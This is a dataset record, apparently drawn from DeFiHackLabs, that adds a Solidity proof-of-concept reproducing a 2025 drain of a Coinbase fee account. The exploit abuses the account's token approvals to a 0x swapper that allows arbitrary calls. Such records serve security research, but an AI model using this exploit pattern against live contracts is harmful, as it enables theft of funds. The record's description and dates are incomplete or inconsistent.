@@ -1,0 +1,25 @@
+{
+  "id": "defihack_20250801_coinbase",
+  "slug": "coinbase_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "coinbase",
+  "attack_date": "2025-08-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code :",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"../basetest.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : 300k USD\n// Attacker : https://etherscan.io/address/0xC31a49D1c4C652aF57cEFDeF248f3c55b801c649\n// Attack Contract : https://etherscan.io/address/0xF0D539955974b248d763D60C3663eF272dfC6971\n// Vulnerable Contract : \n// Attack Tx : https://etherscan.io/tx/0x33b2cb5bc3c0ccb97f0cc21e231ecb6457df242710dfce8d1b68935f0e05773b\n\n// @Info\n// Vulnerable Contract Code : \n\n// @Analysis\n// Post-mortem : N/A\n// Twitter Guy : https://x.com/deeberiroz/status/1955718986894549344\n// Hacking God : N/A\npragma solidity ^0.8.0;\n\n// 0x swapper\naddress constant MAINNET_SETTLER = 0xDf31A70a21A1931e02033dBBa7DEaCe6c45cfd0f;\naddress constant ANDY = 0x68BbEd6A47194EFf1CF514B50Ea91895597fc91E;\n// coinbase fee receiver account\naddress constant COINBASE_FEE = 0x382fFCe2287252F930E1C8DC9328dac5BF282bA1;\n\ncontract coinbase is BaseTestWithBalanceLog {\n    uint256 blocknumToForkFrom = 23134257 - 1;\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", blocknumToForkFrom);\n        //Change this to the target token to get token balance of,Keep it address 0 if its ETH that is gotten at the end of the exploit\n        fundingToken = ANDY;\n    }\n\n    function testExploit() public balanceLog {\n        // Root cause: A Coinbase fee account accidentally approved multiple ERC-20 tokens to a 0x swapper.\n        // The swapper lets anyone execute arbitrary calls.\n        // For example:\n        // https://etherscan.io/tx/0x8df54ebe76c09cda530f1fccb591166c716000ec95ee5cb37dff997b2ee269f2\n\n        // About 2 hours later (Aug-13-2025 07 PM), the attacker noticed and began exploiting it.\n        AttackContract attackContract = new AttackContract();\n        vm.deal(address(this), 0.01 ether);\n        uint256 fund = 0.00000000000000162 ether;\n        attackContract.attack{value: fund}();\n    }\n}\n\ncontract AttackContract is Test {\n    function attack() public payable {\n        AllowedSlippage memory slippage = AllowedSlippage({\n            recipient: payable(address(0)),\n            buyToken: IERC20(address(0)),\n            minAmountOut: 0\n        });\n        bytes[] memory actions = new bytes[](1);\n        uint256 amount = IERC20(ANDY).balanceOf(COINBASE_FEE);\n        bytes memory action = buildData(0, 10000, ANDY, 0, COINBASE_FEE, msg.sender, amount);\n        actions[0] = action;\n        // bytes32 data = 0xa00dda5ed0267accdf4ac6940000000000000000000000000000000000000000;\n        IMainnetSettler(MAINNET_SETTLER).execute(slippage, actions, \"\");\n    }\n\n    function buildData(\n        uint256 arg0,\n        uint256 arg1,\n        address target,\n        uint256 arg3,\n        address from,\n        address to,\n        uint256 amount\n    ) public pure returns (bytes memory) {\n        // Encode the inner ERC20 transferFrom call\n        bytes memory inner = abi.encodeWithSelector(\n            bytes4(keccak256(\"transferFrom(address,address,uint256)\")),\n            from,\n            to,\n            amount\n        );\n\n        // Encode the outer function call\n        bytes memory data = abi.encodeWithSelector(\n            bytes4(0x38c9c147),\n            arg0,\n            arg1,\n            target,\n            arg3,\n            inner\n        );\n        return data;\n    }\n}\n\nstruct AllowedSlippage {\n    address payable recipient;\n    IERC20 buyToken;\n    uint256 minAmountOut;\n}\n\ninterface IMainnetSettler {\n    function execute(AllowedSlippage calldata slippage, bytes[] calldata actions, bytes32 data)\n        external\n        payable\n        returns (bool);\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2025-08/coinbase_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://x.com/deeberiroz/status/1955718986894549344"
+    ]
+  }
+}
